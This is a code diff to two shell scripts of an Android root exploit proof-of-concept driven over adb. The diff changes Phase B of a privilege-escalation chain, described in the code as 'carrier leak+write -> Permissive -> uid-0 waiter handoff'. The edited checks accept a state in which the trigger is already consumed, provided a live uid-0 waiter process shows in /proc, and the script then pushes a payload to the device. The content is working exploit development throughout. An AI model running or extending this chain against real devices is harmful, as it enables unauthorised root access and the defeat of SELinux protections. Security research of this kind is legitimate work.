@@ -1,0 +1,77 @@
+diff --git a/scripts/reroot_after_boot.sh b/scripts/reroot_after_boot.sh
+index 10d57be..de96048 100755
+--- a/scripts/reroot_after_boot.sh
++++ b/scripts/reroot_after_boot.sh
+@@ -62,9 +62,24 @@ old_time="$(adb shell "cat $old_time_file" 2>&1 | tr -d '\r')"
+ case "$old_time" in
+   ''|*[!0-9]*) fail_phase "$PHASE_B_WAITER_STATE" "unsafe saved_time restore value: $old_time" ;;
+ esac
+-[ "$saved_time" = "$waiter_trigger" ] \
+-  || fail_phase "$PHASE_B_WAITER_STATE" "time_update waiter is not armed: saved_time=$saved_time"
+-echo "boot=1 saved_time=WAITER_ARMED restore_value=$old_time exemptions=null"
++if [ "$saved_time" = "$waiter_trigger" ]; then
++  echo "boot=1 saved_time=WAITER_ARMED restore_value=$old_time exemptions=null"
++else
++  # PS7331.4494N: the time service consumes+normalizes the armed trigger ~30s
++  # into boot (before boot_completed). If that consumption EXECUTED the boot
++  # entry (w/b), the uid-0 time_update waiter is already running and waiting
++  # for Permissive; accept that state only with live-process evidence.
++  case "$saved_time" in
++    ""|*[!0-9]*)
++      fail_phase "$PHASE_B_WAITER_STATE" "time_update waiter is not armed: saved_time=$saved_time" ;;
++  esac
++  waiter_proc="$(adb shell 'grep -l securedStorageLocation/w/b /proc/[0-9]*/cmdline 2>/dev/null | head -1' 2>&1 | tr -d '\r')"
++  case "$waiter_proc" in
++    /proc/[0-9]*/cmdline) : ;;
++    *) fail_phase "$PHASE_B_WAITER_STATE" "trigger consumed ($saved_time) but no live w/b waiter process: $waiter_proc" ;;
++  esac
++  echo "boot=1 saved_time=NUMERIC_CONSUMED waiter_proc=$waiter_proc restore_value=$old_time exemptions=null"
++fi
+ 
+ if [ -n "$payload_device" ]; then
+   adb push "$payload_device" /data/local/tmp/__reroot_payload.sh >/dev/null 2>&1 \
+diff --git a/scripts/root_poc.sh b/scripts/root_poc.sh
+index 9853a45..ebc1f78 100755
+--- a/scripts/root_poc.sh
++++ b/scripts/root_poc.sh
+@@ -116,8 +116,9 @@ prepare_retry_after_spent_primitive() {
+       sleep 10
+       adb wait-for-device || true
+       check_device
+-      [ "$(armed_status)" = ARMED ] \
+-        || die "waiter was not armed for retry attempt $retry_number"
++      if [ "$(armed_status)" != ARMED ] && ! waiter_alive; then
++        die "waiter was not armed for retry attempt $retry_number"
++      fi
+       ;;
+     *)
+       die "waiter state is neither armed nor safely numeric after reboot: $state"
+@@ -125,6 +126,14 @@ prepare_retry_after_spent_primitive() {
+   esac
+ }
+ 
++waiter_alive() {
++  # PS7331.4494N: the time service consumes the armed trigger ~30s into boot
++  # (before boot_completed) but EXECUTES it first, leaving the uid-0 waiter
++  # process live. Treat that consumed-but-live state as an acceptable Phase B
++  # precondition when the w/b process actually exists.
++  adb shell 'grep -l securedStorageLocation/w/b /proc/[0-9]*/cmdline 2>/dev/null | head -1' 2>/dev/null | tr -d '\r' | grep -q '^/proc/[0-9]*/cmdline$'
++}
++
+ root_flow() {
+   generate_payload
+   payload="$([ "${1:-}" ] && echo "$1" || echo "$payload_default")"
+@@ -158,7 +167,12 @@ root_flow() {
+     current_waiter_state="$(armed_status)"
+     case "$current_waiter_state" in
+       ARMED) : ;;
+-      NUMERIC*) die "Phase B cannot start: time_update waiter is unarmed ($current_waiter_state); re-stage it on a dedicated staging boot" ;;
++      NUMERIC*)
++        if waiter_alive; then
++          echo "waiter trigger consumed with live w/b waiter process; proceeding"
++        else
++          die "Phase B cannot start: time_update waiter is unarmed ($current_waiter_state); re-stage it on a dedicated staging boot"
++        fi ;;
+       *) die "Phase B cannot start with invalid waiter state: $current_waiter_state" ;;
+     esac
+     echo "** PHASE B: root chain attempt $attempt/$max_attempts (carrier leak+write -> Permissive -> uid-0 waiter handoff) **"
